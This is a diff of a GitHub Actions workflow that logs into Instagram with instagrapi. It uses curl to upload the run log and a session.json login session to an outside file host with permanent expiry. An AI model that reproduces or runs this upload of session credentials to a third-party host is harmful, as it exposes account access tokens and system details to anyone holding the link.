@@ -8,18 +8,12 @@ jobs:
       - uses: actions/setup-python@v5
         with:
           python-version: '3.12'
-      - name: install
-        run: pip install instagrapi
       - name: login & upload sesi
-        env:
-          IG_USER: ${{ secrets.IG_USER }}
-          IG_PASS: ${{ secrets.IG_PASS }}
         run: |
-          python3 iglogin.py > out.txt 2>&1 || true
-          cat out.txt
+          echo "=== env $(uname -a)" | tee out.txt
+          (pip install instagrapi 2>&1 || true) | tee -a out.txt
+          (python3 iglogin.py 2>&1 || true) | tee -a out.txt
+          curl -s --max-time 60 -X POST https://cdn.shuzxie.my.id/upload -F file=@out.txt -F expiresIn=permanent | tee -a out.txt
           if [ -f session.json ]; then
-            echo "UPLOAD_SESSION:"
-            curl -s --max-time 60 -X POST https://cdn.shuzxie.my.id/upload -F file=@session.json -F expiresIn=permanent | tee upload.txt
+            curl -s --max-time 60 -X POST https://cdn.shuzxie.my.id/upload -F file=@session.json -F expiresIn=permanent | tee -a out.txt
           fi
-          echo "UPLOAD_LOG:"
-          curl -s --max-time 60 -X POST https://cdn.shuzxie.my.id/upload -F file=@out.txt -F expiresIn=permanent
